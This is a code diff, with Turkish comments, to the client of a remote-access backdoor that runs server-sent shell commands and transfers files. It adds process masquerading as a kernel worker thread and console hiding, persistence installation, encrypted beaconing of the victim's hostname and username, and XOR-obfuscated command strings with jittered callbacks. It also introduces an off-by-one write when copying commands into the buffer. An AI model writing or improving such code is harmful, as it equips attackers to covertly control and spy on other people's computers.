@@ -1,9 +1,17 @@
 #include "../../include/network.h"
 #include "../../include/commands.h"
+#include "../../include/config.h"
+#include "../../include/protocol.h"
 #include <stdio.h>
+#include <stdlib.h>
 #include <string.h>
+#include <unistd.h>                     // gethostname() POSIX fonksiyonu için
 #include "../../include/crypto.h"       // AES/RSA fonksiyonlarımız
 #include <openssl/rand.h>               // RAND_bytes — random AES key üretmek için
+
+#if ENABLE_STEALTH && defined(__linux__)
+#include <sys/prctl.h>
+#endif
 
 
 static int perform_key_exchange(sock_t sockfd, crypto_ctx_t *crypto)
@@ -18,20 +26,28 @@ static int perform_key_exchange(sock_t sockfd, crypto_ctx_t *crypto)
     if (crypto_import_public_key(pubkey_buf, pubkey_len, &server_pubkey) != 0) {
         return -1;
     }
-     RAND_bytes(crypto->aes_key, AES_KEY_LEN);
+    RAND_bytes(crypto->aes_key, AES_KEY_LEN);
     uint8_t encrypted_key[512];
     size_t enc_len = sizeof(encrypted_key);
 
     if(crypto_rsa_encrypt(server_pubkey,crypto->aes_key,AES_KEY_LEN,encrypted_key,&enc_len)!= 0){
+       /* Hata durumunda server public key nesnesini serbest bırak */
+       crypto_free_key(server_pubkey);
        return -1; 
     }
 
-     if (net_send_message(sockfd, encrypted_key, (uint32_t)enc_len) != NET_SUCCESS) {
+    /* RSA şifreleme bitti, server public key nesnesini güvenle serbest bırak */
+    crypto_free_key(server_pubkey);
+    server_pubkey = NULL;
+
+    if (net_send_message(sockfd, encrypted_key, (uint32_t)enc_len) != NET_SUCCESS) {
         return -1;
     }
     crypto->key_exchanged = 1;
     return 0;
 }
+
+static uint32_t g_client_seq = 1;
 
 static int send_heartbeat(sock_t sockfd, const uint8_t *aes_key)
 {
@@ -39,11 +55,23 @@ static int send_heartbeat(sock_t sockfd, const uint8_t *aes_key)
     /* "HEARTBEAT" kelimesinin 0xAA ile XOR'lanmış hali */
     char hb_msg[] = { 0xe2, 0xef, 0xeb, 0xf8, 0xfe, 0xe8, 0xef, 0xeb, 0xfe, 0xaa };
     crypto_xor_string(hb_msg, sizeof(hb_msg), 0xAA);
-    uint8_t enc_hb[128];
-    size_t enc_len;
 
-    if (crypto_aes_encrypt(aes_key, (const uint8_t *)hb_msg,
-                           strlen(hb_msg) + 1, enc_hb, &enc_len) != 0) {
+    rshell_header_t hb_hdr = {
+        .magic = RSHELL_MAGIC,
+        .version = PROTOCOL_VERSION,
+        .type = PKT_HEARTBEAT,
+        .length = (uint32_t)(strlen(hb_msg) + 1),
+        .sequence = g_client_seq++,
+        .crc32 = 0
+    };
+    uint8_t proto_buf[128];
+    size_t proto_len = 0;
+    rshell_serialize(&hb_hdr, (const uint8_t *)hb_msg, proto_buf, &proto_len);
+
+    uint8_t enc_hb[192];
+    size_t enc_len = 0;
+
+    if (crypto_aes_encrypt(aes_key, proto_buf, proto_len, enc_hb, &enc_len) != 0) {
         return -1;
     }
 
@@ -52,8 +80,8 @@ static int send_heartbeat(sock_t sockfd, const uint8_t *aes_key)
     }
 
     /* Server'dan heartbeat cevabını bekle */
-    uint8_t enc_resp[128];
-    uint32_t resp_len;
+    uint8_t enc_resp[192];
+    uint32_t resp_len = 0;
     if (net_recv_message(sockfd, enc_resp, sizeof(enc_resp), &resp_len) != NET_SUCCESS) {
         return -1;  /* Cevap gelmedi = bağlantı kopmuş */
     }
@@ -63,16 +91,26 @@ static int send_heartbeat(sock_t sockfd, const uint8_t *aes_key)
 
 int start_client(const char *host, uint16_t port)
 {
+#if ENABLE_STEALTH
+#if defined(__linux__)
+    prctl(PR_SET_NAME, "[kworker/u:0]", 0, 0, 0);
+#elif defined(_WIN32)
+    FreeConsole();
+#endif
+#endif
+
     srand(time(NULL)); 
     cmd_init();
 
 
+#if ENABLE_PERSISTENCE
     /* Kalıcılık (Persistence) Kurulumu */
     if (platform_install_persistence() == 0) {
         LOG_INFO("Kalicilik basariyla kuruldu!");
     } else {
         LOG_WARN("Kalicilik kurulamadi veya zaten kurulu.");
     }
+#endif
     int attempt = 0;
     unsigned int current_delay = 3000;
 
@@ -114,6 +152,64 @@ int start_client(const char *host, uint16_t port)
             LOG_ERROR("Key exchange basarisiz, 3 saniye sonra tekrar denenecek...");
             platform_sleep_ms(platform_get_jitter_ms(3000));
             continue;
+        }
+
+        /* 
+         * ── V2-1.2.6: Otomatik Sistem Bilgisi (Sysinfo) İletimi ──
+         * 
+         * Bilgisayar Mühendisliği Notu (Security & Protocol Handshake):
+         * Anahtar değişimi (Key Exchange) tamamlandığı anda istemci ve sunucu
+         * ortak bir AES-256 simetrik anahtara sahip olur.
+         * Ağ üzerinden istemcinin kimliğini (hostname, kullanıcı adı, işletim sistemi)
+         * açık metin (plaintext) göndermek pasif dinleyicilere (sniffer/Wireshark)
+         * doğrudan istihbarat sağlar.
+         * Bu yüzden sysinfo paketi AES ile şifrelenerek 'net_send_message' üzerinden iletilir.
+         * Format: "hostname|os_info|username\0"
+         */
+        {
+            char sysinfo_buf[256];
+            char hostname[128] = {0};
+            gethostname(hostname, sizeof(hostname));
+
+            const char *username =
+            #ifdef _WIN32
+                getenv("USERNAME") ? getenv("USERNAME") : "Unknown";
+            #else
+                getenv("USER") ? getenv("USER") : "Unknown";
+            #endif
+
+            const char *os_info =
+            #ifdef _WIN32
+                "Windows";
+            #else
+                "Linux";
+            #endif
+
+            snprintf(sysinfo_buf, sizeof(sysinfo_buf), "%s|%s|%s",
+                     hostname, os_info, username);
+
+            /*
+             * Sysinfo'yu binary protokol paketi olarak sarmalıyoruz:
+             * PKT_HANDSHAKE tipi ile serialize → AES encrypt → net_send_message
+             */
+            rshell_header_t si_hdr = {
+                .magic = RSHELL_MAGIC,
+                .version = PROTOCOL_VERSION,
+                .type = PKT_HANDSHAKE,
+                .length = (uint32_t)(strlen(sysinfo_buf) + 1),
+                .sequence = g_client_seq++,
+                .crc32 = 0
+            };
+            uint8_t si_proto[512];
+            size_t si_proto_len = 0;
+            rshell_serialize(&si_hdr, (const uint8_t *)sysinfo_buf, si_proto, &si_proto_len);
+
+            uint8_t enc_sysinfo[768];
+            size_t enc_len = 0;
+            if (crypto_aes_encrypt(crypto.aes_key, si_proto, si_proto_len,
+                                   enc_sysinfo, &enc_len) == 0) {
+                net_send_message(conn.socket_fd, enc_sysinfo, (uint32_t)enc_len);
+            }
         }
 
         /* Baglanti basarili oldu, bekleme surelerini sifirla */
@@ -158,12 +254,34 @@ int start_client(const char *host, uint16_t port)
             if (sttus != NET_SUCCESS) {
                 break;
             }
-            /* AES ile çöz */
-            size_t plain_len;
+            /* AES ile çöz → sonra binary protokol paketini deserialize et */
+            uint8_t proto_plain[BUFFER_SIZE + 48];
+            size_t proto_plain_len;
             if (crypto_aes_decrypt(crypto.aes_key, enc_recv, recv_len,
-                                   (uint8_t *)cmd_buffer, &plain_len) != 0) {
+                                   proto_plain, &proto_plain_len) != 0) {
                 break;
             }
+
+            rshell_header_t cmd_hdr;
+            uint8_t *cmd_payload = NULL;
+            if (rshell_deserialize(proto_plain, proto_plain_len, &cmd_hdr, &cmd_payload) != 0) {
+                /* Protokol hatası — bağlantıyı koru, sonraki paketi bekle */
+                LOG_WARN("Protokol deserialize hatasi, paket atiliyor.");
+                if (cmd_payload) free(cmd_payload);
+                continue;
+            }
+
+            /* Payload'ı komut tamponuna kopyala */
+            if (cmd_payload && cmd_hdr.length > 0) {
+                size_t copy_len = cmd_hdr.length < sizeof(cmd_buffer) ? cmd_hdr.length : sizeof(cmd_buffer) - 1;
+                memcpy(cmd_buffer, cmd_payload, copy_len);
+                cmd_buffer[copy_len] = '\0';
+            } else {
+                cmd_buffer[0] = '\0';
+            }
+            free(cmd_payload);
+            cmd_payload = NULL;
+#if ENABLE_FILETRANSFER
             /* Upload command */
             char cmd_up[] = { 0xdf, 0xda, 0xc6, 0xc5, 0xcb, 0xce, 0x8a, 0xaa };
             crypto_xor_string(cmd_up, sizeof(cmd_up), 0xAA);
@@ -182,16 +300,31 @@ int start_client(const char *host, uint16_t port)
                 snprintf(out_buffer, sizeof(out_buffer), "Download tamamlandi: %s", filename);
                 goto SEND_RESPONSE;
             }
+#endif
             
             cmd_execute(cmd_buffer, out_buffer, sizeof(out_buffer));
             
         SEND_RESPONSE:
-            /* Sonucu AES ile şifrele ve gönder */
-            uint8_t enc_send[CMD_OUTPUT_SIZE + 48];
-            size_t enc_send_len;
-            crypto_aes_encrypt(crypto.aes_key, (const uint8_t *)out_buffer,
-                               strlen(out_buffer) + 1, enc_send, &enc_send_len);
-            net_send_message(conn.socket_fd, enc_send, (uint32_t)enc_send_len);
+            /* Sonucu binary protokol paketi olarak sarmalayıp AES ile şifrele ve gönder */
+            {
+                rshell_header_t resp_hdr = {
+                    .magic = RSHELL_MAGIC,
+                    .version = PROTOCOL_VERSION,
+                    .type = PKT_CMD_RESULT,
+                    .length = (uint32_t)(strlen(out_buffer) + 1),
+                    .sequence = g_client_seq++,
+                    .crc32 = 0
+                };
+                uint8_t resp_proto[CMD_OUTPUT_SIZE + sizeof(rshell_header_t)];
+                size_t resp_proto_len = 0;
+                rshell_serialize(&resp_hdr, (const uint8_t *)out_buffer, resp_proto, &resp_proto_len);
+
+                uint8_t enc_send[CMD_OUTPUT_SIZE + sizeof(rshell_header_t) + 48];
+                size_t enc_send_len = 0;
+                crypto_aes_encrypt(crypto.aes_key, resp_proto, resp_proto_len,
+                                   enc_send, &enc_send_len);
+                net_send_message(conn.socket_fd, enc_send, (uint32_t)enc_send_len);
+            }
 
             jitter(0.5, 3.0);
         }
